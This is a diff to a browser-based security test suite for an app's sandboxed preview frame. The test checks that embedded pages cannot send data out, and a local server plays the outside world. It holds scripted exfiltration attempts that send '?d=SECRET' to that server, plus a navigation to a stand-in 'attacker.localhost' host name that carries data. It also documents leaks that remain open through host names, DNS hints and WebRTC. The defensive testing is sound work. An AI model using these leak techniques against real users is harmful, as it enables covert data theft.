@@ -13,14 +13,21 @@ import {
 import { markerScript } from "../src/freeduet/preview/point-mode";
 
 /**
- * D418, in a real browser: the policy of the APP's own document (`app/index.html`) is what stops a
- * previewed page from taking its own frame to a web address. The app here is the real `index.html`
- * with the preview frame added to it, framed as the card and the preview page frame it. A second
- * server, another origin, plays the outside world: it counts every TCP connection, so a connection
- * opened early counts too.
+ * D418, in a real browser: what the policy of the APP's own document (`app/index.html`) does to a
+ * previewed page that takes its frame to another web address. The app here is the real `index.html`
+ * with the preview frame added to it. A second server, another origin, plays the outside world: it
+ * records every TCP connection and the bytes that came on it.
  *
- * NOT COVERED, and known: WebRTC. A previewed page can still send packets with it, and no policy a
- * browser reads today stops that (docs/M1_PLAN.md, section 353).
+ * WHAT IS PROVEN: no request reaches that server, so no path, query or form body leaves that way.
+ * WHAT IS NOT CLOSED: the browser still opens a connection for a refused navigation, and with `https`
+ * sends the host name in it, so data put in a host name leaves. The last case holds that, so a browser
+ * that stops doing it turns this file red and the documents are corrected (docs/M1_PLAN.md, 353).
+ * NOT OBSERVABLE HERE: `preconnect` and `dns-prefetch` hints added by script, and WebRTC. The hints do
+ * nothing under an automation launch, and the listener is TCP only. All three send data in a browser
+ * a person uses (measured by hand, section 353).
+ *
+ * THE BROWSER is the full Chromium binary. Playwright's default headless shell opens no connection for
+ * a refused navigation, and so hides the leak. Names resolve to nothing outside this machine.
  *
  * Skipped when the machine has no Chromium for Playwright; `PREVIEW_TEST_CHROMIUM` names a binary.
  * CI runs it in the `computer (real browser)` job, where a missing browser is a failure.
@@ -36,9 +43,16 @@ const WEBSANDBOX = createRequire(
   ),
 ).resolve("@jetbrains/websandbox");
 
-const executablePath = process.env.PREVIEW_TEST_CHROMIUM;
+const executablePath =
+  process.env.PREVIEW_TEST_CHROMIUM || chromium.executablePath();
 const browser: Browser | null = await chromium
-  .launch(executablePath ? { executablePath } : {})
+  .launch({
+    executablePath,
+    args: [
+      "--no-proxy-server",
+      "--host-resolver-rules=MAP * ~NOTFOUND, EXCLUDE 127.0.0.1, EXCLUDE *.localhost",
+    ],
+  })
   .catch((error) => {
     // The CI job that installs a browser must run these, never skip them.
     if (process.env.OPENBOT_COMPUTER_BROWSER === "1") throw error;
@@ -46,8 +60,11 @@ const browser: Browser | null = await chromium
   });
 const browserTest = test.skipIf(!browser);
 
-/** What reached the outside world: one entry per connection, with its request line when it sent one. */
+/** What reached the outside world: the bytes of each connection, empty when it sent none. */
 const outside: string[] = [];
+/** The request lines and other bytes that arrived, connections that sent nothing left out. */
+const sent = () =>
+  outside.filter(Boolean).map((data) => data.split("\r\n")[0] as string);
 const sockets = new Set<Socket>();
 let world: Server;
 let away = "";
@@ -58,10 +75,10 @@ let appOrigin = "";
 beforeAll(async () => {
   world = createServer((socket) => {
     sockets.add(socket);
-    const entry = outside.push("connection") - 1;
+    const entry = outside.push("") - 1;
     socket.on("error", () => {});
     socket.on("data", (data) => {
-      outside[entry] = data.toString("latin1").split("\r\n")[0] ?? "data";
+      outside[entry] += data.toString("latin1");
       socket.end(
         "HTTP/1.1 200 OK\r\nContent-Type: text/html\r\nContent-Length: 0\r\nConnection: close\r\n\r\n",
       );
@@ -171,17 +188,25 @@ function waysOut(): Record<string, string> {
     top: `try { top.location.href = ${to("top")}; } catch {}`,
     nested: `const f = document.createElement("iframe"); f.src = ${to("nested")}; document.body.appendChild(f);`,
     ping: `const a = document.createElement("a"); a.href = "#x"; a.ping = ${to("ping")}; document.body.appendChild(a); a.click();`,
-    preconnect: `for (const rel of ["preconnect", "prefetch"]) { const l = document.createElement("link"); l.rel = rel; l.href = ${to("hint")}; document.head.appendChild(l); }`,
   };
 }
 
-/** The ways that do leave when the app's page has no policy: what proves the listener sees them. */
+/**
+ * The ways that do send when the app's page has no policy: the positive control. The others (a form, a
+ * new window, the top window, a nested frame, a ping) are refused by the sandbox or the preview's own
+ * policy with or without the app's line, so for them this file guards unchanged behaviour. In point
+ * mode a scripted click has no control either.
+ */
 const OPEN_WITHOUT_POLICY = [
   "href",
   "replace",
   "refresh",
+  "click",
+  "clickSelf",
+  "open",
   "redirect",
   "blob",
+  "data",
 ] as const;
 
 /** Runs each way out in its own frame and returns what reached the outside world. */
@@ -215,7 +240,7 @@ async function leave(
     // The app's window is where it was: the frames took nothing with them.
     expect(page.url()).toBe(`${appOrigin}/channel/abc`);
     expect(page.context().pages()).toHaveLength(1);
-    return [...outside];
+    return sent();
   } finally {
     await page.close();
   }
@@ -223,7 +248,7 @@ async function leave(
 
 for (const place of PLACES) {
   browserTest(
-    `${place}: no way out of the preview frame sends anything`,
+    `${place}: no way out of the preview frame sends a request`,
     async () => {
       expect(await leave(place, Object.entries(waysOut()))).toEqual([]);
     },
@@ -239,14 +264,24 @@ for (const place of PLACES) {
         OPEN_WITHOUT_POLICY.map((name) => [name, all[name] as string]),
         "?no-policy",
       );
-      for (const path of ["href", "replace", "refresh", "redirected", "hop"])
+      // Point mode's script takes every click, so a scripted click sends nothing there even unguarded.
+      const clicks = place === "point mode" ? [] : ["click", "click-self"];
+      for (const path of [
+        "href",
+        "replace",
+        "refresh",
+        "open-self",
+        "redirected",
+        "hop",
+        ...clicks,
+      ])
         expect(reached.join("\n")).toContain(`GET /${path}?d=SECRET`);
     },
     30_000,
   );
 
   browserTest(
-    `${place}: a person's click on a full web address sends nothing`,
+    `${place}: a person's click on a full web address sends no request`,
     async () => {
       outside.length = 0;
       const page = await openApp();
@@ -262,7 +297,7 @@ for (const place of PLACES) {
         ]);
         await page.frameLocator("#f").locator("a").click();
         await page.waitForTimeout(800);
-        expect(outside).toEqual([]);
+        expect(sent()).toEqual([]);
       } finally {
         await page.close();
       }
@@ -270,6 +305,34 @@ for (const place of PLACES) {
     30_000,
   );
 }
+
+browserTest(
+  "NOT CLOSED: a refused navigation still carries the host name out",
+  async () => {
+    outside.length = 0;
+    const page = await openApp();
+    try {
+      const port = new URL(away).port;
+      await addFrames(page, [
+        {
+          id: "f",
+          srcDoc: documentFor(
+            "page",
+            `<body><script>location.href = "https://typed-secret.attacker.localhost:${port}/path-stays";</script></body>`,
+          ),
+        },
+      ]);
+      await page.waitForTimeout(1500);
+      const bytes = outside.join("");
+      // The TLS hello names the host; the path is inside the request, which is never sent.
+      expect(bytes).toContain("typed-secret.attacker.localhost");
+      expect(bytes).not.toContain("path-stays");
+    } finally {
+      await page.close();
+    }
+  },
+  30_000,
+);
 
 browserTest(
   "the preview still draws, its # links still move and point mode still answers",
